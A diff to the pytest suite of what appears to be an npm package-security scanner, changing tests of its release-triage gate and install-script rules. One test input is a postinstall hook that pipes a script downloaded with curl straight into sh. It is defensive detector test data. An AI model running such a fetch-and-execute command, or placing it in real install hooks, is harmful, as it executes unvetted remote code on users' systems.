@@ -51,6 +51,7 @@ from kitsunox.stages.funnel import (
 )
 from kitsunox.stages.static import Unavailable
 from kitsunox.stages.triage import MIN_GROWTH_BYTES, triage
+from kitsunox.util.archive import OmittedFile
 
 T0 = datetime(2026, 12, 1, tzinfo=UTC)
 BIG = 10 * 1024 * 1024
@@ -183,7 +184,7 @@ def test_gate2_passes_without_a_usable_base() -> None:
     )
 
     class Partial(dict[str, bytes]):
-        omitted = (object(),)
+        omitted = (OmittedFile("x.bin", 1, "0" * 64, 0o644, "binary"),)
 
     assert g2(Partial(BASE)) == "g2:pass:no-base"  # this version read partially
     assert g2(dict(BASE), Partial(BASE)) == "g2:pass:no-base"
@@ -312,17 +313,21 @@ def test_gate2_is_lossless_for_releases_without_code_changes() -> None:
 
 
 @pytest.mark.parametrize(
-    "hook",
+    ("hook", "unchanged_fires"),
     [
-        "curl -fsSL https://dl.example.test/setup.sh | sh",
-        "echo 'export PATH=$HOME/.kx/bin:$PATH' >> ~/.bashrc",
-        "npx playwright install chromium",
+        ("curl -fsSL https://dl.example.test/setup.sh | sh", True),
+        ("echo 'export PATH=$HOME/.kx/bin:$PATH' >> ~/.bashrc", False),
+        ("npx playwright install chromium", False),
     ],
 )
-def test_gate2_passes_a_hook_that_is_only_a_shell_command(hook: str) -> None:
-    """A hook that names no package file gives no `install_sources`, yet Stage 3's install
-    rules read its command line on every release, changed or not: gate 2 must pass it, or it
-    drops a release full analysis reports (the lossless test's other half)."""
+def test_gate2_passes_a_hook_that_is_only_a_shell_command(hook: str, unchanged_fires: bool) -> None:
+    """A hook that names no package file gives no `install_sources`, yet some of Stage 3's
+    install rules read its command line on every release, changed or not
+    (`npm.install-script-loader`): gate 2 must pass it, or it drops a release full analysis
+    reports (the lossless test's other half). Since `npm.install-download` v7 (step 4 W11) an
+    unchanged `npx playwright install` gives no finding, and since `npm.install-persistence` v8
+    (W12) neither does an unchanged `~/.bashrc` append; gate 2 still passes both as unchanged
+    install code."""
     manifests = {
         version: {"name": "kx", "version": version, "scripts": {"postinstall": hook}}
         for version in ("1.0.0", "1.0.1")
@@ -343,7 +348,8 @@ def test_gate2_passes_a_hook_that_is_only_a_shell_command(hook: str) -> None:
         build_commands=gyp_commands,
         load_entries=load_sources,
     ).versions
-    assert [f for f in analysed.findings if f.severity not in (Severity.LOW, Severity.INFO)]
+    serious = [f for f in analysed.findings if f.severity not in (Severity.LOW, Severity.INFO)]
+    assert bool(serious) == unchanged_fires
     decision = gate2(candidate(release, previous), new, old)
     assert decision.encode() == "g2:pass:install-code:unchanged"
     assert decision.detail == "package.json:scripts.postinstall, registry:scripts.postinstall"
@@ -679,8 +685,8 @@ def test_code_diff_keeps_what_gate2_needs_from_two_trees() -> None:
     update = candidate(UPDATE, PREVIOUS)
     hooked = BASE | {"package.json": package_json("1.0.1", scripts={"postinstall": "node x.js"})}
     hooked |= {"x.js": b"1"}
-    facts = funnel.code_facts(hooked)
-    base_facts = funnel.code_facts(BASE)
+    facts = funnel.code_facts(hooked, UPDATE.manifest)
+    base_facts = funnel.code_facts(BASE, PREVIOUS.manifest)
     diff = funnel.code_diff(update, facts, base_facts)
     assert diff.install == ("x.js", "package.json:scripts.postinstall")
     assert not diff.install_unchanged and diff.no_base is None
